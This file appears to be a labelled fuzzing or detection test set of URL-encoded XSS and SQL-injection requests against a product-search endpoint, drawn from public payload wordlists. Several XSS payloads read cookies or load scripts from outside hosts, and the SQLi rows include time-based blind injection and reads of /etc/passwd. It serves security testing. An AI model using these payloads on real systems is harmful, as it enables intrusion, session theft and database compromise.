+xss,GET,/rest/products/search?q=%27%3Cscript%3Ewindow.onload%3Dfunction%28%29%7Bdocument.forms%5B0%5D.message.value%3D%271%27%3B%7D%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20contenteditable%20onkeyup%3Dalert%281%29%3Epress%20any%20key%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3C--%60%3Cimg%2Fsrc%3D%60%20onerror%3Dalert%281%29%3E%20--%21%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cobject%20data%3D%22data%3Atext%2Fhtml%3Bbase64%2CPHNjcmlwdD4gdmFyIHhociA9IG5ldyBYTUxIdHRwUmVxdWVzdCgpOyB4aHIub3BlbignR0VUJywgJ2h0dHA6Ly94c3NtZS5odG1sNXNlYy5vcmcveHNzbWUyJywgdHJ1ZSk7IHhoci5vbmxvYWQgPSBmdW5jdGlvbigpIHsgYWxlcnQoeGhyLnJlc3BvbnNlVGV4dC5tYXRjaCgvY29va2llID0gJyguKj8pJy8pWzFdKSB9OyB4aHIuc2VuZCgpOyA8L3NjcmlwdD4%3D%22%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%60-alert%281%29%22%3E%27onload%3D%22%60%3Csvg%2F1%3D%27,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3C%21--%3E%3CscRipT%20src%3D%2F%2F14.rs%3E,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3CIMG%20SRC%3D%27vbscript%3Amsgbox%28%22XSS%22%29%27%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cinput%20autofocus%20onblur%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cobject%20data%3D%22http%3A%2F%2Fcorkami.googlecode.com%2Fsvn%2F%21svn%2Fbc%2F480%2Ftrunk%2Fmisc%2Fpdf%2Fhelloworld_js_X.pdf%22%3E%3F,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CLINK%20REL%3D%22stylesheet%22%20HREF%3D%22javascript%3Aalert%28%27XSS%27%29%3B%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E%20var%2Bx%2B%3D%2BshowModelessDialog%2B%28this%29%3B%20alert%28x.document.cookie%29%3B%20%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CSCRIPT%3Edocument.write%28%22%3CSCRI%22%29%3B%3C%2FSCRIPT%3EPT%20SRC%3D%22http%3A%2F%2Fha.ckers.org%2Fxss.js%22%3E%3C%2FSCRIPT%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%22onmouseover%3Dalert%281%29%2F%2F,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%22%3E%3Csvg%20onload%3Dalert%281%29%2F%2F,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CsCriPt%20x%3E%28%28%28confirm%29%29%29%60%60%3C%2FscRipt%20x%3E,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3CMETA%20HTTP-EQUIV%3D%22refresh%22%20CONTENT%3D%220%3Burl%3Ddata%3Atext%2Fhtml%3Bbase64%2CPHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CBODY%20ONLOAD%3Dalert%28%27XSS%27%29%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CMETA%20HTTP-EQUIV%3D%22refresh%22%20CONTENT%3D%220%3B%20URL%3Dhttp%3A%2F%2F%3BURL%3Djavascript%3Aalert%28%27XSS%27%29%3B%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%22autofocus%2Fonfocus%3Dalert%281%29%2F%2F,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cx%09onxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cmeta%20http-equiv%3D%22refresh%22%20content%3D%220%3Bjavascript%26colon%3Balert%281%29%22%2F%3E%3F,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CA%20href%3D%22javascript%26colon%3Bconfirm%28%29%22%3Eclick,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3Cx%20oncontextmenu%3Dalert%281%29%3Eright%20click%20this%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cbody%20onresize%3Dalert%281%29%3Epress%20F12%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Csvg%3E%3Cscript%20xlink%3Ahref%3Ddata%3A%2Calert%281%29%20%2F%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3C%2Fscript%3E%3Csvg%20onload%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%2Fsrc%3D%26%23100%26%2397%26%23116%26%2397%3Atext%2F%26%23x6a%26%23x61%26%23x76%26%23x61%26%23x73%26%23x63%26%23x72%26%23x69%26%23x000070%26%23x074%2C%26%23x0061%3B%26%23x06c%3B%26%23x0065%3B%26%23x00000072%3B%26%23x00074%3B%281%29%3E%3C%2Fscript%3E%20%3F,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Ca%20%20href%3D%22data%3Atext%2Fhtml%3Bblabla%2C%26%2360%26%23115%26%2399%26%23114%26%23105%26%23112%26%23116%26%2332%26%23115%26%23114%26%2399%26%2361%26%2334%26%23104%26%23116%26%23116%26%23112%26%2358%26%2347%26%2347%26%23115%26%23116%26%23101%26%23114%26%23110%26%23101%26%23102%26%2397%26%23109%26%23105%26%23108%26%23121%26%2346%26%23110%26%23101%26%23116%26%2347%26%23102%26%23111%26%23111%26%2346%26%23106%26%23115%26%2334%26%2362%26%2360%26%2347%26%23115%26%2399%26%23114%26%23105%26%23112%26%23116%26%2362%26%238203%22%3EClick%20%20Me%3C%2Fa%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3C%25%3C%21--%27%25%3E%3Cscript%3Ealert%281%29%3B%3C%2Fscript%20--%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%5C%22%3Balert%28%27XSS%27%29%3B%2F%2F,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cscript%3EObject.defineProperty%28window%2C%20%27Safe%27%2C%20%7Bvalue%3A%7B%7D%7D%29%3BObject.defineProperty%28Safe%2C%20%27get%27%2C%20%7Bvalue%3Afunction%28%29%20%7Breturn%20document.cookie%7D%7D%29%3Balert%28Safe.get%28%29%29%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Exhr%3Dnew%20ActiveXObject%28%22Msxml2.XMLHTTP%22%29%3Bxhr.open%28%22GET%22%2C%22%2Fxssme2%22%2Ctrue%29%3Bxhr.onreadystatechange%3Dfunction%28%29%7Bif%28xhr.readyState%3D%3D4%26%26xhr.status%3D%3D200%29%7Balert%28xhr.responseText.match%28%2F%27%28%5B%5E%27%5D%2B%29%2F%29%5B1%5D%29%7D%7D%3Bxhr.send%28%29%3B%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cform%20action%3Djavascript%3Aalert%281%29%3E%3Cinput%20type%3Dsubmit%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CSTYLE%3EBODY%7B-moz-binding%3Aurl%28%22http%3A%2F%2Fha.ckers.org%2Fxssmoz.xml%23xss%22%29%7D%3C%2FSTYLE%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CIMG%20STYLE%3D%22xss%3Aexpr%2F%2AXSS%2A%2Fession%28alert%28%27XSS%27%29%29%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%27%20onmouseover%3Dalert%28%2FXSS%2F%29,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20contenteditable%20onpaste%3Dalert%281%29%3Epaste%20here%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cx%20onxxx%3Dalert%281%29%201%3D%27,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CdeTAiLs%2Fopen%2FoNtoGGle%3Dconfirm%28%29%3E,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3Csvg%3E%3Cscript%20%3F%3Ealert%281%29,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E%3Cbr%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3C%3Cscr%5C0ipt%2Fsrc%3Dhttp%3A%2F%2Fxss.com%2Fxss.js%3E%3C%2Fscript,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CD3%2FOnpOinTeReENter%3Dconfirm%60%60%3Eclick%20here,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3CIMG%20SRC%3D%22javascript%3Aalert%28%27XSS%27%29%22,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cx%20OnXxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cform%3E%3Cbutton%20formaction%3Djavascript%26colon%3Balert%281%29%3ECLICKME,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%2Fonxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E%2B-%2B-1-%2B-%2Balert%281%29%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CSTYLE%20type%3D%22text%2Fcss%22%3EBODY%7Bbackground%3Aurl%28%22javascript%3Aalert%28%27XSS%27%29%22%29%7D%3C%2FSTYLE%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CSTYLE%3E%40im%5Cport%27%5Cja%5Cvasc%5Cript%3Aalert%28%22XSS%22%29%27%3B%3C%2FSTYLE%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Ealert%28document.documentElement.innerHTML.match%28%2F%27%28%5B%5E%27%5D%2B%29%2F%29%5B1%5D%29%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CSCRIPT%20SRC%3D%22http%3A%2F%2Fha.ckers.org%2Fxss.jpg%22%3E%3C%2FSCRIPT%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cbody%20onorientationchange%3Dalert%281%29%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%22%3E%3Cimg%20src%3D1%20onerror%3Dalert%281%29%3E.gif,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Csvg%3E%3Ca%20xmlns%3Axlink%3Dhttp%3A%2F%2Fwww.w3.org%2F1999%2Fxlink%20xlink%3Ahref%3D%3F%3E%3Ccircle%20r%3D400%20%2F%3E%3Canimate%20attributeName%3Dxlink%3Ahref%20begin%3D0%20from%3Djavascript%3Aalert%281%29%20to%3D%26%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cx%0Aonxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3E%20var%2BMouseEvent%3Dfunction%2BMouseEvent%28%29%7B%7D%3B%20MouseEvent%3DMouseEvent%20var%2Btest%3Dnew%2BMouseEvent%28%29%3B%20test.isTrusted%3Dtrue%3B%20test.type%3D%27click%27%3B%20%20document.getElementById%28%22safe123%22%29.click%3Dfunction%28%29%2B%7Balert%28Safe.get%28%29%29%3B%7D%20document.getElementById%28%22safe123%22%29.click%28test%29%3B%20%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CscRiPt%20y%3D%22%3E%3C%22%3E%2F%2A%3CsCRipt%2A%20%2A%2Fprompt%28%29%3C%2Fscript,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%3Cx%2Fonxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CSTYLE%3E%40import%27http%3A%2F%2Fha.ckers.org%2Fxss.css%27%3B%3C%2FSTYLE%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CD3%2FOnMouSEenTer%3D%5B2%5D.find%28confirm%29%3Ez,,XSS/human-friendly/XSS-Somdev.txt
+xss,GET,/rest/products/search?q=%27%27%3B%21--%22%3CXSS%3E%3D%26%7B%28%29%7D,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Ca%20href%3D%22jAvAsCrIpT%26colon%3Balert%26lpar%3B1%26rpar%3B%22%3EX%3C%2Fa%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20ondblclick%3Dalert%281%29%3Edouble%20click%20this%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Efunction%20x%28window%29%20%7B%20eval%28location.hash.substr%281%29%29%20%7D%3C%2Fscript%3E%3Ciframe%20id%3Diframe%20src%3D%22javascript%3Aparent.x%28window%29%22%3E%3Ciframe%3E%23var%20xhr%20%3D%20new%20window.XMLHttpRequest%28%29%3Bxhr.open%28%27GET%27%2C%20%27http%3A%2F%2Fxssme.html5sec.org%2Fxssme2%27%2C%20true%29%3Bxhr.onload%20%3D%20function%28%29%20%7B%20alert%28xhr.responseText.match%28%2Fcookie%20%3D%20%27%28.%2A%3F%29%27%2F%29%5B1%5D%29%20%7D%3Bxhr.send%28%29%3B,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cimg%20src%3Dhttp%3A%2F%2Fwww.google.fr%2Fimages%2Fsrpr%2Flogo3w.png%20onload%3Dalert%28this.ownerDocument.cookie%29%20width%3D0%20height%3D%200%20%2F%3E%20%23,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=SRC%3D%26%2310%3CIMG%206%3B%26%2397%3B%26%23118%3B%26%2397%3B%26%23115%3B%26%2399%3B%26%23114%3B%26%23105%3B%26%23112%3B%26%23116%3B%26%2358%3B%26%2397%3B%26%23108%3B%26%23101%3B%26%23114%3B%26%23116%3B%26%2340%3B%26%2339%3B%26%2388%3B%26%2383%3B%26%2383%3B%26%2339%3B%26%2341%3B%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CIMG%20SRC%3D%22livescript%3A%5Bcode%5D%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=x%E2%80%9D%3C%2Ftitle%3E%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%0Donxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%27%22--%3E%3C%2Fstyle%3E%3C%2Fscript%3E%3Cscript%3Eshadowlabs%280x000045%29%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CDIV%20STYLE%3D%22background-image%3A%20url%28javascript%3Aalert%28%27XSS%27%29%29%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3CIMG%20SRC%3D%22%20%26%2314%3B%20%20javascript%3Aalert%28%27XSS%27%29%3B%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3C%3F%20echo%28%27%3CSCR%29%27%3B,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Exhr%3Dnew%20ActiveXObject%28%22Msxml2.XMLHTTP%22%29%3Bxhr.open%28%22GET%22%2C%22%2Fxssme2%22%2Ctrue%29%3Bxhr.onreadystatechange%3Dfunction%28%29%7Bif%28xhr.readyState%3D%3D4%26%26xhr.status%3D%3D200%29%7Balert%28xhr.responseText.match%28%2F%27%28%5B%5E%27%5D%2B%29%2F%29%5B1%5D%29%7D%7D%3Bxhr.send%28%29%3B%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3CLAYER%20SRC%3D%22http%3A%2F%2Fha.ckers.org%2Fscriptlet.html%22%3E%3C%2FLAYER%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cscript%2Fsrc%3D%22data%26colon%3Btext%2Fj%5Cu0061v%5Cu0061script%2C%5Cu0061lert%28%27%5Cu0061%27%29%22%3E%3C%2Fscript%20a%3D%5Cu0061%20%26%20%2F%3D%2F,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Ealert%281%29%3C%2Fscript%3E,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cscript%3Evar%20x%20%3D%20document.createElement%28%27iframe%27%29%3Bdocument.body.appendChild%28x%29%3Bvar%20xhr%20%3D%20x.contentWindow.XMLHttpRequest%28%29%3Bxhr.open%28%27GET%27%2C%20%27http%3A%2F%2Fxssme.html5sec.org%2Fxssme2%27%2C%20true%29%3Bxhr.onload%20%3D%20function%28%29%20%7B%20alert%28xhr.responseText.match%28%2Fcookie%20%3D%20%27%28.%2A%3F%29%27%2F%29%5B1%5D%29%20%7D%3Bxhr.send%28%29%3B%3C%2Fscript%3E,,XSS/human-friendly/XSS-Jhaddix.txt
+xss,GET,/rest/products/search?q=%3Cx%20oncut%3Dalert%281%29%3Ecopy%20this%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CX%20OnXxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cx%20contenteditable%20onkeypress%3Dalert%281%29%3Epress%20any%20key%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cx%20onxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3Cmenu%20id%3Dx%20contextmenu%3Dx%20onshow%3Dalert%281%29%3Eright%20click%20me%21,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CIMG%20SRC%3D%22jav%26%23x09%3Bascript%3Aalert%28%27XSS%27%29%3B%22%3E,,XSS/human-friendly/XSS-RSNAKE.txt
+xss,GET,/rest/products/search?q=%3Cx%201%3D%271%27onxxx%3D1,,XSS/human-friendly/XSS-BruteLogic.txt
+xss,GET,/rest/products/search?q=%3CsCrIpt%2F%22%3Ca%22%2FsrC%3Ddata%3A%3D%22.%3Ca%2C%5B8%5D.some%28confirm%29%3E,,XSS/human-friendly/XSS-Somdev.txt
+sqli_uri,GET,/rest/products/search?q=admin%27or%201%3D1%20or%20%27%27%3D%27,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=distinct,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%20uname%20like%20%27%25,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%26,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=3.10E%2B17,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=--sp_password,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=or,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%20user%20like%20%27%25,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%3B%20exec%20xp_regread,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=0%20or%201%3D1,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=hi%27%29%20or%20%28%27a%27%3D%27a,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%7C%7C6,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%20%277659%27%3D%277659,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=declare%20%40q%20nvarchar%20%284000%29%20select%20%40q%20%3D,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=x%27%20AND%20userid%20IS%20NULL%3B%20--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%29%3Bwaitfor%20delay%20%270%3A0%3A__TIME__%27--,,Databases/SQLi/Generic-BlindSQLi.fuzzdb.txt
+sqli_uri,GET,/rest/products/search?q=%28sqlvuln%29,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%203%3D3,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%20or%20sleep%28__TIME__%29%23,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20union%20select%201%2Cload_file%28%27%2Fetc%2Fpasswd%27%29%2C1%2C1%2C1%3B,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%5E%27,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=password%3A%2A%2F%3D1--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%2A%28%7C%28objectclass%3D%2A%29%29,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%20%22,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%2A%28%7C%28objectclass%3D%2A%29%29,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%22%29%20or%20%28%221%22%3D%221%22%2F%2A,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%20%27x%27%3D%27x,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%22or%201%3D1%20or%20%22%22%3D%22,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=a%27%20waitfor%20delay%20%270%3A0%3A10%27--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%3Bwaitfor%20delay%20%270%3A0%3A__TIME__%27--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%18%20or%203%3D3%20--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%29%3Bwaitfor%20delay%20%270%3A0%3A__TIME__%27--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20and%201%3D%28%20if%28%28load_file%28char%28110%2C46%2C101%2C120%2C11%20...,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20select%20name%20from%20syscolumns%20where%20id%20%3D%20%28sele%20...,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=declare%20%40s%20varchar%2822%29%20select%20%40s%20%3D,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%20%27%27-%27,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22-%22,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%201%3D1,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%3B%20or%20%271%27%3D%271%27,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%22%20%23,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%27%29%20or%20%28%271%27%3D%271,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%7C%7CUTL_HTTP.REQUEST,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=having,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%2F%2F%2A,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%20a%3Da--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%29%20or%20sleep%28__TIME__%29%3D%22,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%22%20or%20%221%22%3D%221%22%23,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%20%28EXISTS%29,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%22%2F%2A,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=declare%20%40q%20nvarchar%20%28200%29%200x730065006c00650063%20...,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%29%29%20or%20pg_sleep%28__TIME__%29--,,Databases/SQLi/Generic-BlindSQLi.fuzzdb.txt
+sqli_uri,GET,/rest/products/search?q=%20group%20by%20userid%20having%201%3D1--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%20username%20like%20%27%25,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%20username%20like%20char%2837%29%3B,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%27%29%20or%20%28%271%27%3D%271%27%2F%2A,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=or%200%3D0%20--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%20or%201%3D1--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%7C%7C%276,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%29%20or%20pg_sleep%28__TIME__%29--,,Databases/SQLi/Generic-BlindSQLi.fuzzdb.txt
+sqli_uri,GET,/rest/products/search?q=%22%29%29%20or%20benchmark%2810000000%2CMD5%281%29%29%23,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=a%27%20or%201%3D1--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%22%20or%20sleep%28__TIME__%29%3D%22,,Databases/SQLi/Generic-BlindSQLi.fuzzdb.txt
+sqli_uri,GET,/rest/products/search?q=admin%27%29%20or%20%271%27%3D%271,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=handler,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20or%20pg_sleep%28__TIME__%29--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=23%20OR%201%3D1,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%3B%20begin%20declare%20%40var%20varchar%288000%29%20set%20%40var%3D%27%20...,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%3Bwaitfor%20delay%20%270%3A0%3A__TIME__%27--,,Databases/SQLi/Generic-BlindSQLi.fuzzdb.txt
+sqli_uri,GET,/rest/products/search?q=%29%20or%20%28%27x%27%3D%27x,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=1234%20%22%20AND%201%3D0%20UNION%20ALL%20SELECT%20%22admin%22%2C%20%2281dc9bdb52d04dc20036dbd8313ed055,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=admin%27%20%23,,Databases/SQLi/quick-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%27%29%20or%20sleep%28__TIME__%29%3D%27,,Databases/SQLi/Generic-BlindSQLi.fuzzdb.txt
+sqli_uri,GET,/rest/products/search?q=x%27%20AND%20email%20IS%20NULL%3B%20--,,Databases/SQLi/Generic-SQLi.txt
+sqli_uri,GET,/rest/products/search?q=%20union%20select%20%2A%20from%20users%20where%20login%20%3D%20char%20...,,Databases/SQLi/Generic-SQLi.txt
